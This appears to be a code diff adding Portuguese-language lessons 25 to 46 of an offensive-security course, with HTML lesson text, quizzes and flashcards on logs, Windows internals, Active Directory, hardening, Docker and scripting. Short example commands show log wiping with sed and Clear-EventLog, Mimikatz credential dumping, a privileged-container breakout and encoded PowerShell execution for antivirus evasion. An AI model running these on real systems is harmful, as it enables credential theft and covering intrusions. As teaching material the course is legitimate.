+                            <li><strong>`/var/log/auth.log` :</strong> (Debian/Ubuntu) Log de autenticação (logins SSH, falhas de senha). Onde o Blue Team procurará tentativas de força bruta.</li>
+                            <li><strong>`/var/log/wtmp` / `/var/log/utmp` :</strong> Registros de login e sessões ativas/anteriores.</li>
+                        </ul>
+                        
+                        <h3>Leitura de Logs (Ferramentas)</h3>
+                        <ul>
+                            <li><strong>`cat /var/log/auth.log | grep "Failed password"` :</strong> Busca por falhas de autenticação.</li>
+                            <li><strong>`journalctl` :</strong> Leitura dos logs gerenciados pelo Systemd. Mais complexo, mas mais completo.</li>
+                        </ul>
+                        
+                        <h4>Limpeza de Logs (Técnica Ofensiva)</h4>
+                        <p>Em vez de apagar o arquivo inteiro (o que levanta uma bandeira vermelha), o atacante tenta remover apenas as linhas relevantes do seu ataque.</p>
+                        <div class="code-block">
+                            # Limpando logs (Exemplo perigoso - Apenas em laboratório)
+                            <br>
+                            $ sed -i '/attacker_ip/d' /var/log/auth.log # Remove a linha que contém o IP do atacante.
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual técnica de limpeza de logs é mais furtiva?", a: "Remover apenas as linhas específicas do ataque", options: ["Apagar todo o diretório /var/log/", "Renomear o arquivo de log", "Remover apenas as linhas específicas do ataque", "Desligar o serviço de log"] }
+                    ], 
+                    flashcards: [
+                        { front: "/var/log/auth.log", back: "Logs de autenticação (SSHs, Logins)." },
+                        { front: "Journalctl", back: "Comando para ler logs do Systemd." }
+                    ] 
+                    },
+                    { key: 'a26', title: '26. Interno do Windows', subtitle: 'Arquitetura NT e Componentes Chave', content: `
+                        <h2>Arquitetura Windows: Alvos Críticos em Memória</h2>
+                        <p>O Windows (Arquitetura NT) tem um modelo de segurança baseado em objetos e processos, sendo o alvo principal a memória onde as credenciais são armazenadas temporariamente.</p>
+                        
+                        <h3>LSASS (Local Security Authority Subsystem Service)</h3>
+                        <p><strong>O que é:</strong> Processo crítico que gerencia a segurança local e a autenticação. É o principal alvo de ataques de roubo de credenciais (Mimikatz).</p>
+                        <p><strong>Ataque:</strong> O atacante, após obter um shell de administrador, despeja o conteúdo da memória do LSASS para extrair senhas em texto claro ou hashes (NTLM) de usuários logados (incluindo Domain Admins).</p>
+                        
+                        <h3>SAM (Security Account Manager)</h3>
+                        <p>Armazena os hashes de senhas dos **usuários locais**. Não é o alvo principal em redes com Active Directory, mas é importante para escalada local.</p>
+                        
+                        <h3>Registry (Registro)</h3>
+                        <p>Banco de dados central de configurações. É um local primário para **persistência** do malware (ex: chaves `Run` ou `RunOnce`).</p>
+                        <div class="code-block">
+                            # Exemplo de ataque LSASS (Ferramenta Mimikatz)
+                            <br>
+                            > privilege::debug
+                            <br>
+                            > sekurlsa::logonpasswords full # Extrai credenciais em texto/hash do LSASS
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual processo do Windows é um alvo primário para roubo de credenciais em memória (ex: Mimikatz)?", a: "LSASS", options: ["Task Manager", "Explorer.exe", "LSASS", "Winlogon.exe"] }
+                    ], 
+                    flashcards: [
+                        { front: "LSASS", back: "Processo que armazena credenciais em memória (Alvo Mimikatz)." },
+                        { front: "Registry (Alvo)", back: "Persistência do malware (Chaves Run)." }
+                    ] 
+                    },
+                    { key: 'a27', title: '27. Gestão de usuários no Windows', subtitle: 'Grupos, UAC e Permissões NTFS', content: `
+                        <h2>Controle de Acesso no Windows</h2>
+                        <p>O Windows usa um modelo de controle de acesso baseado em SIDs (Security Identifiers) e grupos de segurança.</p>
+                        
+                        <h3>Grupos de Alto Privilégio</h3>
+                        <p>O objetivo do atacante é sempre entrar em um desses grupos:</p>
+                        <ul>
+                            <li><strong>Administrators (Local):</strong> Controle total sobre a máquina local.</li>
+                            <li><strong>Domain Admins (Active Directory):</strong> Controle total sobre o Domínio.</li>
+                        </ul>
+                        
+                        <h3>UAC (User Account Control)</h3>
+                        <p>Recurso de segurança que exige a elevação de privilégio (um prompt "Sim/Não") para tarefas administrativas. O Pentester busca técnicas de **UAC Bypass** para rodar o payload com privilégios de Administrador sem o prompt ser exibido.</p>
+                        
+                        <h3>Permissões NTFS</h3>
+                        <p>Sistema de permissões granular do Windows. O atacante busca diretórios ou serviços que tenham permissões de **escrita** para usuários comuns (o que permite a substituição de um arquivo legítimo por um payload malicioso - DLL Hijacking, etc.).</p>
+                        <div class="code-block">
+                            # Comando para verificar privilégios no Windows (prompt de comando)
+                            <br>
+                            > whoami /priv # Mostra os privilégios atuais (Ex: Se 'SeDebugPrivilege' estiver ativo, LSASS Dump é mais fácil)
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual ataque visa contornar o prompt de elevação do Windows sem que o usuário perceba?", a: "UAC Bypass", options: ["Pass-the-Hash", "Golden Ticket", "UAC Bypass", "Lateral Movement"] }
+                    ], 
+                    flashcards: [
+                        { front: "UAC Bypass", back: "Contornar o User Account Control para elevação silenciosa." },
+                        { front: "Domain Admins", back: "Grupo de maior privilégio em uma rede com Active Directory." }
+                    ] 
+                    },
+                    { key: 'a28', title: '28. Active Directory – conceitos básicos', subtitle: 'Domínios, Controladores de Domínio e Kerberos', content: `
+                        <h2>Active Directory (AD): O Reino do Pentester Interno</h2>
+                        <p>O AD é o serviço de diretório centralizado da Microsoft, gerencia identidades (usuários), máquinas e recursos em 90% das redes corporativas. Comprometer o AD é o objetivo final de muitos Pentests internos.</p>
+                        
+                        <h3>Componentes Chave</h3>
+                        <ul>
+                            <li><strong>Domain Controller (DC):</strong> Servidor que hospeda o banco de dados do AD (NTDS.dit) e o protocolo **Kerberos**. É o alvo nº 1.</li>
+                            <li><strong>Domínio:</strong> Um limite lógico de segurança e administração.</li>
+                            <li><strong>Kerberos:</strong> O protocolo de autenticação padrão. Ele usa **Tickets** (TGT, TGS) e é a fonte das vulnerabilidades mais avançadas (Pass-the-Hash, Golden Ticket).</li>
+                        </ul>
+                        
+                        <h4>Ataques Críticos ao AD</h4>
+                        <ul>
+                            <li><strong>Pass-the-Hash (PtH):</strong> Reutilizar o hash da senha (NTLM) de um usuário para autenticação, sem precisar quebrar a senha.</li>
+                            <li><strong>Golden Ticket:</strong> O atacante falsifica o TGT (Ticket Granting Ticket) mestra, garantindo acesso perpétuo a qualquer recurso no domínio, mesmo que a senha do usuário seja alterada.</li>
+                        </ul>
+                        <div class="code-block">
+                            # Comando de enumeração no AD (Via PowerShell, se tiver acesso)
+                            <br>
+                            > Get-ADUser -Filter * -Properties * | Select SamAccountName, Description, PwdLastSet
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual protocolo de autenticação do AD é alvo de ataques como Golden Ticket?", a: "Kerberos", options: ["LDAP", "Kerberos", "NTLM", "SMB"] }
+                    ], 
+                    flashcards: [
+                        { front: "Domain Controller (DC)", back: "Servidor que hospeda o banco de dados NTDS.dit e Kerberos." },
+                        { front: "Golden Ticket", back: "Falsificação do ticket mestre Kerberos para acesso perpétuo." }
+                    ] 
+                    },
+                    { key: 'a29', title: '29. Políticas de segurança no Windows', subtitle: 'GPO (Group Policy Object)', content: `
+                        <h2>GPO (Group Policy Object): A Configuração Central</h2>
+                        <p>As GPOs são o mecanismo de configuração em massa. Elas definem políticas de segurança (ex: complexidade de senha, configurações de firewall, restrições de software) para todos os usuários e computadores do Domínio. Um Pentester explora GPOs mal configuradas.</p>
+                        
+                        <h3>Ataque à GPO (Controle de Domínio)</h3>
+                        <p>O atacante procura usuários/grupos que tenham permissão de **escrita** ou **edição** nas GPOs mais importantes. Se o atacante puder editar uma GPO que afeta todos os computadores, ele pode:</p>
+                        <ol>
+                            <li>Desabilitar o Antivírus/EDR em todos os computadores.</li>
+                            <li>Forçar a execução de um script malicioso na inicialização de todas as máquinas.</li>
+                        </ol>
+                        
+                        <h4>Ordem de Processamento</h4>
+                        <p>As GPOs são aplicadas na ordem **LSDOU** (Local, Site, Domain, Organizational Unit). A política mais específica (OU) geralmente **sobrescreve** as menos específicas (Domain).</p>
+                        <div class="code-block">
+                            # Ferramenta de enumeração de GPO (Kali)
+                            <br>
+                            $ enum4linux -G target_ip # Tenta obter informações de GPOs e grupos (Reconhecimento).
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual é o principal risco de um atacante obter permissão de escrita em uma GPO?", a: "Desabilitar o Antivírus ou forçar a execução de malware em massa", options: ["Alterar a senha do usuário local", "Desabilitar o Antivírus ou forçar a execução de malware em massa", "Excluir o banco de dados SAM", "Alterar o nome do domínio"] }
+                    ], 
+                    flashcards: [
+                        { front: "GPO", back: "Configuração de segurança em massa (Regras de Domínio)." },
+                        { front: "Ordem de Aplicação GPO", back: "LSDOU (Local, Site, Domain, OU)." }
+                    ] 
+                    },
+                    { key: 'a30', title: '30. Logs de segurança no Windows', subtitle: 'Event Viewer e Auditoria', content: `
+                        <h2>Event Viewer: A Fonte de Informação Forense</h2>
+                        <p>O Event Viewer (Visualizador de Eventos) é o sistema de logs do Windows. O atacante deve saber quais eventos ele desencadeia para limpar seus rastros ou se esconder. O Blue Team o usa para caça a ameaças.</p>
+                        
+                        <h3>Logs Chave</h3>
+                        <ul>
+                            <li><strong>Log de Segurança:</strong> Contém eventos de logon, logoff, falhas de autenticação e atividades de privilégio. **Foco do Blue Team.**</li>
+                            <li><strong>Log do Sistema:</strong> Eventos de drivers, inicialização e serviços.</li>
+                            <li><strong>Log de Aplicação:</strong> Eventos gerados por software instalado.</li>
+                        </ul>
+                        
+                        <h4>IDs de Evento Críticos</h4>
+                        <p>O Blue Team monitora esses IDs. O atacante deve evitá-los ou limpá-los.</p>
+                        <ul>
+                            <li><strong>4624 (Logon de Sucesso):</strong> Essencial para rastrear onde o atacante se move.</li>
+                            <li><strong>4625 (Falha de Logon):</strong> Indica ataque de força bruta.</li>
+                            <li>**4688 (Criação de Processo):** Se a auditoria estiver ligada, mostra o comando exato que foi executado (ex: o payload do Powershell).</li>
+                        </ul>
+                        
+                        <h4>Limpeza de Logs (PowerShell)</h4>
+                        <p>No Windows, o comando para limpar um log inteiro é usado se o atacante não se importar em deixar uma bandeira vermelha (`Log Limpo` é suspeito).</p>
+                        <div class="code-block">
+                            # Limpando o log de segurança com PowerShell (Apenas em laboratório)
+                            <br>
+                            > Clear-EventLog -LogName Security
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual Event ID representa um 'Logon de Sucesso' no Windows?", a: "4624", options: ["4625", "4688", "4624", "1102"] }
+                    ], 
+                    flashcards: [
+                        { front: "4625", back: "Falha de Logon (Força Bruta)." },
+                        { front: "Event Viewer", back: "Ferramenta de visualização de logs do Windows." }
+                    ] 
+                    },
+                    { key: 'a31', title: '31. Endurecimento de sistemas operacionais', subtitle: 'Minimização da Superfície de Ataque', content: `
+                        <h2>Hardening: Tornando o Sistema Difícil de Quebrar</h2>
+                        <p>Hardening (Endurecimento) é o processo de configurar um sistema operacional de forma a torná-lo o mais seguro possível, removendo serviços e recursos desnecessários para **minimizar a Superfície de Ataque**.</p>
+                        
+                        <h3>Superfície de Ataque (O Foco do Pentester)</h3>
+                        <p>É a soma de todos os pontos onde um atacante pode tentar entrar ou extrair dados (Ex: portas abertas, serviços rodando, APIs, interfaces web). O Pentester busca pontos que o Hardening ignorou.</p>
+                        
+                        <h3>Técnicas de Hardening (Defesa)</h3>
+                        <ul>
+                            <li>**Princípio do Mínimo Privilégio (PoLP):** Dar apenas o mínimo de permissões necessárias para o usuário/serviço realizar seu trabalho. O atacante busca violar o PoLP.</li>
+                            <li>**Desabilitar Serviços:** Desativar serviços de rede (Ex: FTP, Telnet, SMBv1) que não são usados e são vulneráveis.</li>
+                            <li>**Fechamento de Portas:** O Firewall deve seguir a regra de **"Deny All"** (Negar Tudo) e só permitir o que é explicitamente necessário.</li>
+                        </ul>
+                        <div class="code-block">
+                            # Encontrando portas abertas (O que o Hardening deveria ter fechado)
+                            <br>
+                            $ nmap target_ip # Se portas desnecessárias (Ex: 21/FTP) estiverem abertas, Hardening falhou.
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual princípio do Hardening visa reduzir o risco, dando apenas as permissões mínimas necessárias?", a: "Princípio do Mínimo Privilégio", options: ["Princípio da Complexidade de Senha", "Princípio do Mínimo Privilégio", "Princípio da Redundância", "Princípio do Backup"] }
+                    ], 
+                    flashcards: [
+                        { front: "Hardening Objetivo", back: "Minimizar a Superfície de Ataque." },
+                        { front: "PoLP", back: "Princípio do Mínimo Privilégio." }
+                    ] 
+                    },
+                    { key: 'a32', title: '32. Controle de patches e atualizações', subtitle: 'Patches, Vulnerabilidade e Priorização', content: `
+                        <h2>Gerenciamento de Patches: A Falha Mais Comum</h2>
+                        <p>A falta de aplicação de patches (correções de segurança) é a causa **número 1** de violações. O Pentester sabe que a maioria das empresas falha em corrigir vulnerabilidades antigas, mas críticas.</p>
+                        
+                        <h3>O Ciclo de Exploração</h3>
+                        <ol>
+                            <li>Vulnerabilidade é descoberta (ex: Log4Shell - CVE-2021-44228).</li>
+                            <li>O fabricante lança o **Patch** (a correção).</li>
+                            <li>O atacante desenvolve o **Exploit** (código para aproveitar a falha).</li>
+                        </ol>
+                        <p>Se o patch não for aplicado, o atacante usa o exploit pronto (*Proof of Concept - PoC*).</p>
+                        
+                        <h3>Priorização com CVSS</h3>
+                        <p>O Pentester deve focar em sistemas não corrigidos que tenham um **CVSS** (Severidade) alto e um **PoC** (Prova de Conceito) disponível publicamente. Isso indica que a exploração é fácil e o impacto é grande.</p>
+                        <div class="code-block">
+                            # Nmap NSE (Vulnerabilidade) - Buscando a falha
+                            <br>
+                            $ nmap -p 445 --script smb-vuln-ms17-010 target_ip # Teste para EternalBlue (falha de patch)
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "A ausência de qual item é a causa número 1 de violações conhecidas?", a: "Patches de Segurança", options: ["Antivírus", "Firewall", "Patches de Segurança", "MFA"] }
+                    ], 
+                    flashcards: [
+                        { front: "Patch", back: "Correção para uma vulnerabilidade." },
+                        { front: "PoC", back: "Proof of Concept (Exploit de demonstração)." }
+                    ] 
+                    },
+                    { key: 'a33', title: '33. Bota segura e BIOS/UEFI', subtitle: 'Medidas de Segurança no Boot', content: `
+                        <h2>Ataques de Acesso Físico (Ataque de Baixo Nível)</h2>
+                        <p>Se o atacante tiver acesso físico à máquina (acesso local), ele tentará iniciar o sistema com um SO malicioso (Live USB) para contornar o Windows/Linux. A segurança do boot impede isso.</p>
+                        
+                        <h3>UEFI Secure Boot</h3>
+                        <p><strong>Função:</strong> Garante que o sistema operacional (e seus drivers) só inicialize se o código for assinado digitalmente por uma chave confiável (Microsoft). Isso impede a injeção de rootkits no processo de boot.</p>
+                        
+                        <h3>Senha da BIOS/UEFI</h3>
+                        <p>Essencial para evitar que um atacante local:</p>
+                        <ol>
+                            <li>Desabilite o Secure Boot.</li>
+                            <li>Altere a Ordem de Boot (para iniciar do USB).</li>
+                            <li>Desabilite o TPM (Trusted Platform Module).</li>
+                        </ol>
+                        
+                        <h4>Ataque de Cold Boot (Se a Criptografia Falhar)</h4>
+                        <p>Se a criptografia de disco (BitLocker) estiver em uso, mas a máquina estiver ligada, um atacante pode reiniciar e resfriar a memória para extrair as chaves de criptografia antes que elas sejam apagadas (Ex: Usando líquido refrigerador).</p>
+                    `, 
+                    quiz: [
+                        { q: "Qual recurso impede a injeção de rootkits, garantindo que o SO só inicie com código assinado?", a: "UEFI Secure Boot", options: ["BitLocker", "TPM", "UEFI Secure Boot", "HDD Password"] }
+                    ], 
+                    flashcards: [
+                        { front: "Secure Boot", back: "Só permite código assinado no boot." },
+                        { front: "Senha BIOS", back: "Impede alteração na ordem de boot (Ataque Físico)." }
+                    ] 
+                    },
+                    { key: 'a34', title: '34. VirtualBox e VMWare para laboratórios', subtitle: 'Configurações Avançadas e Snapshots', content: `
+                        <h2>Profissionalizando o Laboratório</h2>
+                        <p>A gestão eficiente da sua plataforma de virtualização (Hypervisor) economiza tempo e aumenta a segurança dos seus testes.</p>
+                        
+                        <h3>Snapshots (O Santo Graal)</h3>
+                        <p>Você deve tirar um Snapshot em **três momentos**:</p>
+                        <ol>
+                            <li>**Após a Instalação Limpa:** O ponto de partida seguro.</li>
+                            <li>**Antes de um Exploit Crítico:** Permite a repetição instantânea do ataque sem reconfiguração.</li>
+                            <li>**Após o Hardening:** Se você estiver testando as defesas, volte para o estado defendido.</li>
+                        </ol>
+                        
+                        <h3>Modo de Rede e Pivoteamento</h3>
+                        <p>Para simular ambientes complexos, você precisará de VMs com múltiplas placas de rede (Multi-homed):</p>
+                        <ul>
+                            <li><strong>VM Kali:</strong> Placa 1 (NAT p/ Internet), Placa 2 (Host-Only p/ Lab).</li>
+                            <li><strong>VM Alvo (DC):</strong> Placa 1 (Host-Only p/ Lab), Placa 2 (Outra Host-Only p/ Segmento 2).</li>
+                        </ul>
+                        <p>Isso simula o pivoteamento (usar o primeiro alvo comprometido como ponte para atacar um segundo segmento de rede).</p>
+                    `, 
+                    quiz: [
+                        { q: "O recurso Snapshot no VirtualBox é mais útil para qual finalidade em um laboratório ofensivo?", a: "Reverter o sistema para um estado limpo após um ataque destrutivo", options: ["Aumentar o espaço em disco", "Reverter o sistema para um estado limpo após um ataque destrutivo", "Compartilhar o SO host", "Sincronizar o horário"] }
+                    ], 
+                    flashcards: [
+                        { front: "Função do Snapshot", back: "Reversão imediata do estado da VM." },
+                        { front: "Pivoteamento (VM)", back: "VM com múltiplas placas de rede (Ataque a segmentos diferentes)." }
+                    ] 
+                    },
+                    { key: 'a35', title: '35. Contêineres e Docker – riscos de segurança', subtitle: 'Container Breakout e Hardening', content: `
+                        <h2>Docker e Contêineres: Uma Superfície de Ataque Enganosa</h2>
+                        <p>Contêineres (Docker, Kubernetes) são leves e isolados. Contudo, o isolamento é frágil. Se um atacante sair do contêiner (`Container Breakout`), ele tem acesso ao sistema operacional host (o servidor principal).</p>
+                        
+                        <h3>O Ataque Crítico: Container Breakout</h3>
+                        <p>O `Container Breakout` (saída do contêiner) geralmente é causado por:</p>
+                        <ol>
+                            <li>**Privilégios Elevados:** Rodar o contêiner com a flag `--privileged` ou como usuário `root`.</li>
+                            <li>**Montagem de Volume Incorreta:** Montar o sistema de arquivos do host (ex: `/etc` do host) dentro do contêiner com permissão de escrita.</li>
+                        </ol>
+                        
+                        <h3>Hardening de Contêineres (Defesa)</h3>
+                        <p>A defesa exige que você:</p>
+                        <ul>
+                            <li>**Princípio do Mínimo Privilégio:** Rodar o processo principal como um usuário não-root (Ex: `USER www-data` no Dockerfile).</li>
+                            <li>**Restrição de Capacidades:** Não dar mais capacidades do que o contêiner precisa.</li>
+                        </ul>
+                        <div class="code-block">
+                            # Comando de Execução perigoso (Permite o Container Breakout)
+                            <br>
+                            $ docker run --privileged -v /:/host_root ubuntu chroot /host_root # Monta o root do host e tenta um chroot.
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual falha de configuração permite o Container Breakout?", a: "Rodar o contêiner com privilégios de root ou montagem de volume incorreta", options: ["Usar o Linux", "Rodar o contêiner com privilégios de root ou montagem de volume incorreta", "Usar apenas 1GB de RAM", "Não usar o Kubernetes"] }
+                    ], 
+                    flashcards: [
+                        { front: "Container Breakout", back: "Escalada de privilégios para sair do contêiner para o SO Host." },
+                        { front: "Melhor Prática Docker", back: "Não rodar contêineres como usuário root." }
+                    ] 
+                    },
+                    { key: 'a36', title: '36. Criptografia de disco (BitLocker, LUKS)', subtitle: 'Proteção de Dados em Repouso', content: `
+                        <h2>Proteção de Dados: Criptografia de Disco (FDE)</h2>
+                        <p>A Criptografia de Disco Completo (FDE) protege os dados quando o sistema está **desligado** ou o disco é removido (ex: roubo de laptop). É um controle **Preventivo** contra acesso físico não autorizado.</p>
+                        
+                        <h3>Ferramentas de Criptografia</h3>
+                        <ul>
+                            <li>**BitLocker (Windows):** Solução nativa. Integra-se ao **TPM (Trusted Platform Module)**, um chip físico que armazena as chaves de criptografia e verifica a integridade do boot.</li>
+                            <li>**LUKS (Linux Unified Key Setup):** O padrão de FDE no Linux.</li>
+                        </ul>
+                        
+                        <h4>Limitações (Onde o Attacker Vence)</h4>
+                        <p>A FDE é forte contra roubo, mas inútil se o sistema estiver **ligado** (chaves na memória) ou se o atacante tiver acesso físico antes do boot (tentando reverter a máquina para um estado sem FDE se a BIOS não estiver protegida).</p>
+                        <div class="code-block">
+                            # Defesa (Exemplo de Criptografia de Disco)
+                            <br>
+                            # O ataque só será possível se o atacante extrair a chave da memória (Cold Boot Attack).
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "A Criptografia de Disco (BitLocker/LUKS) protege os dados em qual situação?", a: "Quando o sistema está desligado (dados em repouso)", options: ["Quando o usuário está logado", "Quando o sistema está desligado (dados em repouso)", "Durante a transmissão de rede", "Contra vírus"] }
+                    ], 
+                    flashcards: [
+                        { front: "BitLocker", back: "Criptografia de disco Windows (Integra-se ao TPM)." },
+                        { front: "FDE", back: "Full Disk Encryption (Criptografia de Disco Completo)." }
+                    ] 
+                    },
+                    { key: 'a37', title: '37. Sistemas de arquivos seguros', subtitle: 'Ext4, NTFS e Opções de Montagem', content: `
+                        <h2>Montagem Segura: Fechando Brechas de Execução</h2>
+                        <p>A segurança do sistema de arquivos vai além das permissões de usuário. A forma como os volumes são montados pode ser explorada para executar payloads em locais inseguros.</p>
+                        
+                        <h3>Opções de Montagem Críticas (Hardening)</h3>
+                        <p>No Linux, a tabela `/etc/fstab` define como os volumes são montados. As seguintes opções são essenciais para Hardening:</p>
+                        <ul>
+                            <li><strong>`noexec` :</strong> Impede a execução de binários. **Essencial para `/tmp` e `/var/tmp`**. O atacante tenta rodar payloads que baixou em `/tmp`.</li>
+                            <li><strong>`nosuid` :</strong> Ignora o bit SUID em um volume. **Essencial em volumes removíveis** (USB) para evitar que um atacante use um binário SUID malicioso para escalada local.</li>
+                        </ul>
+                        
+                        <h4>Oportunidade Ofensiva</h4>
+                        <p>O Pentester verifica a ausência da opção `noexec` em `/tmp` e `/var/tmp` para usar esses locais como *staging* (área de preparação) para seus payloads e scripts de escalada.</p>
+                        <div class="code-block">
+                            # Verificando as opções de montagem (Busca por falha de 'noexec' em /tmp)
+                            <br>
+                            $ mount | grep /tmp # Se não aparecer 'noexec', é uma falha de Hardening.
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual opção de montagem Linux impede a execução de binários em um volume, como /tmp?", a: "noexec", options: ["nosuid", "rw", "noexec", "sync"] }
+                    ], 
+                    flashcards: [
+                        { front: "noexec", back: "Impede a execução de arquivos em um volume (Hardening contra /tmp)." },
+                        { front: "nosuid", back: "Ignora o bit SUID." }
+                    ] 
+                    },
+                    { key: 'a38', title: '38. Automação de segurança com scripts', subtitle: 'Introdução ao Bash/PowerShell', content: `
+                        <h2>A Revolução da Automação (Hacker Profissional)</h2>
+                        <p>O Pentester de elite não executa comandos manualmente. Ele gasta 80% do tempo em varredura, enumeração e processamento de dados. A automação (Bash/PowerShell/Python) transforma tarefas de horas em minutos.</p>
+                        
+                        <h3>Por que Automatizar (Vantagem Ofensiva)</h3>
+                        <ul>
+                            <li>**Velocidade e Escala:** Rodar o mesmo teste em centenas de alvos (Ex: Varredura Nmap + Dirb em 500 URLs).</li>
+                            <li>**Consistência:** Garante que todos os passos do seu Kill Chain sejam executados na ordem correta, reduzindo erros humanos.</li>
+                            <li>**Processamento de Output:** O script automatiza o tratamento do resultado (Ex: Extrair IPs da saída do Nmap e alimentar a lista para o Hydra).</li>
+                        </ul>
+                        
+                        <h4>A Linguagem da Plataforma</h4>
+                        <ul>
+                            <li><strong>Bash:</strong> A linguagem padrão do Linux (Kali). Ideal para orquestrar ferramentas de linha de comando.</li>
+                            <li><strong>PowerShell:</strong> A linguagem de script padrão do Windows. Ideal para reconhecimento e pós-exploração interna em redes AD.</li>
+                        </ul>
+                        <div class="code-block">
+                            # Exemplo de Automação (Bash Loop)
+                            <br>
+                            $ for i in \$(cat ips.txt); do nmap -sV $i -oG results/\$i; done # Varre IPs de um arquivo e salva o resultado.
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual é o principal benefício da automação de segurança com scripts?", a: "Acelerar e padronizar tarefas repetitivas em escala", options: ["Aumentar o número de Zero-Days encontrados", "Acelerar e padronizar tarefas repetitivas em escala", "Reduzir o consumo de CPU", "Melhorar a qualidade dos relatórios"] }
+                    ], 
+                    flashcards: [
+                        { front: "Bash", back: "Linguagem de script para Linux (Orquestração de ferramentas)." },
+                        { front: "PowerShell", back: "Linguagem de script para Windows (Ataque interno AD)." }
+                    ] 
+                    },
+                    { key: 'a39', title: '39. PowerShell para segurança ofensiva', subtitle: 'Comandos Essenciais e Execução In-Memory', content: `
+                        <h2>PowerShell (PS): O Binário Confiável do Windows</h2>
+                        <p>O PowerShell é a principal ferramenta de ataque em ambientes Windows porque é nativa e **confiável** (o AV tende a confiar em processos nativos, facilitando a evasão).</p>
+                        
+                        <h3>Execução In-Memory (Evasão de AV)</h3>
+                        <p>O ataque mais furtivo envolve carregar o payload diretamente na memória do PowerShell, sem nunca tocar no disco (arquivo no sistema). O Windows Defender/AV tem dificuldade em escanear a memória.</p>
+                        <div class="code-block">
+                            # Execução In-Memory com PowerShell (Codificação Base64 para ofuscação)
+                            <br>
+                            > powershell.exe -ep bypass -e [payload_em_base64]
+                        </div>
+                        
+                        <h3>Comandos Essenciais (Cmdlets)</h3>
+                        <p>Os comandos (Cmdlets) de rede e Active Directory são o foco:</p>
+                        <ul>
+                            <li><strong>`Invoke-WebRequest` :</strong> Baixar arquivos (payloads) da web.</li>
+                            <li><strong>`Get-Process` / `Get-Service` :</strong> Enumeração de processos/serviços para injeção ou busca por falhas.</li>
+                            <li>**Módulos de AD:** Cmdlets como `Get-ADUser` são usados para enumerar o Domínio.</li>
+                        </ul>
+                    `, 
+                    quiz: [
+                        { q: "Qual técnica de execução do PowerShell é usada para evadir o Antivírus, rodando o payload na memória?", a: "Execução In-Memory", options: ["Execução por Script", "Execução Offline", "Execução em Segundo Plano", "Execução In-Memory"] }
+                    ], 
+                    flashcards: [
+                        { front: "PowerShell (Vantagem)", back: "Binário confiável (Nativo), executa In-Memory." },
+                        { front: "powershell -e", back: "Execução de comandos codificados (Ofuscação)." }
+                    ] 
+                    },
+                    { key: 'a40', title: '40. Bash para segurança ofensiva', subtitle: 'Automatizando o Reconhecimento', content: `
+                        <h2>Bash: O Canivete Suíço do Kali Linux</h2>
+                        <p>O Bash (Bourne Again Shell) é essencial para automatizar o *reconhecimento*, a fase mais demorada do Pentest. Ele permite conectar o output de uma ferramenta ao input de outra (`piping`).</p>
+                        
+                        <h3>Piping e Encadeamento</h3>
+                        <p>O operador `|` (pipe) é fundamental: Ele pega a saída padrão (`stdout`) de um comando e a usa como entrada (`stdin`) para o próximo.</p>
+                        <div class="code-block">
+                            # Exemplo de Piping (Reconhecimento Automatizado)
+                            <br>
+                            $ nmap -p 80,443 target_ip | grep "open" | cut -d " " -f 2 > open_ips.txt 
+                            <br>
+                            # 1. Varre Nmap -> 2. Filtra Linhas com "open" -> 3. Extrai apenas o 2º campo (o IP) -> 4. Salva no arquivo.
+                        </div>
+                        
+                        <h3>Ferramentas de Texto Críticas</h3>
+                        <ul>
+                            <li><strong>`awk`, `sed`, `cut` :</strong> Usados para manipular e extrair dados complexos da saída de ferramentas de varredura (ex: extrair apenas URLs, e-mails ou IPs).</li>
+                            <li><strong>`xargs` :</strong> Permite que a saída (uma lista de itens) seja usada como argumento para outro comando (executando o comando para cada item da lista).</li>
+                        </ul>
+                    `, 
+                    quiz: [
+                        { q: "Qual operador no Bash é usado para conectar a saída de um comando à entrada de outro?", a: "| (Pipe)", options: ["&", ";", "||", "| (Pipe)"] }
+                    ], 
+                    flashcards: [
+                        { front: "| (Pipe)", back: "Conecta saída (stdout) à entrada (stdin) de comandos." },
+                        { front: "xargs", back: "Executa um comando por cada item da lista recebida." }
+                    ] 
+                    },
+                    { key: 'a41', title: '41. Conceitos de roteamento e comutação', subtitle: 'Camada 2 vs Camada 3', content: `<h2>Conteúdo Pendente</h2><p>As Aulas de 41 a 60 (Módulo 3) serão carregadas aqui. Por favor, complete o Quiz da Aula 40 para desbloquear a sequência de Módulo 3. A Aula 41 será sobre <strong>Roteamento e Comutação</strong> e sua importância para o pivoteamento e MitM.</p>`, quiz: [], flashcards: [] },
+                    { key: 'a42', title: '42. Protocolos de rede essenciais (ARP, ICMP, SNMP)', subtitle: 'Alvos de Ataque e Enumeração', content: `<h2>Conteúdo Pendente</h2><p>Preencha esta aula (42) com o conteúdo completo, Quiz e Flashcards para desbloqueá-la.</p>`, quiz: [], flashcards: [] },
+                    { key: 'a43', title: '43. Varredura de portas com Nmap – Fundamentos', subtitle: 'Tipos de Scan e Evasão de Firewall', content: `<h2>Conteúdo Pendente</h2><p>Preencha esta aula (43) com o conteúdo completo, Quiz e Flashcards para desbloqueá-la.</p>`, quiz: [], flashcards: [] },
+                    { key: 'a44', title: '44. Varredura avançada com Nmap e NSE', subtitle: 'Uso de Scripts para Detecção de Vulnerabilidades', content: `<h2>Conteúdo Pendente</h2><p>Preencha esta aula (44) com o conteúdo completo, Quiz e Flashcards para desbloqueá-la.</p>`, quiz: [], flashcards: [] },
+                    { key: 'a45', title: '45. Ataques Man-in-the-Middle (MITM) na LAN', subtitle: 'ARP Spoofing e Captura de Tráfego', content: `<h2>Conteúdo Pendente</h2><p>Preencha esta aula (45) com o conteúdo completo, Quiz e Flashcards para desbloqueá-la.</p>`, quiz: [], flashcards: [] },
+                    { key: 'a46', title: '46. Wireshark para análise de tráfego', subtitle: 'Filtros essenciais e Captura de Credenciais', content: `<h2>Conteúdo Pendente</h2><p>Preencha esta aula (46) com o conteúdo completo, Quiz e Flashcards para desbloqueá-la.</p>`, quiz: [], flashcards: [] },
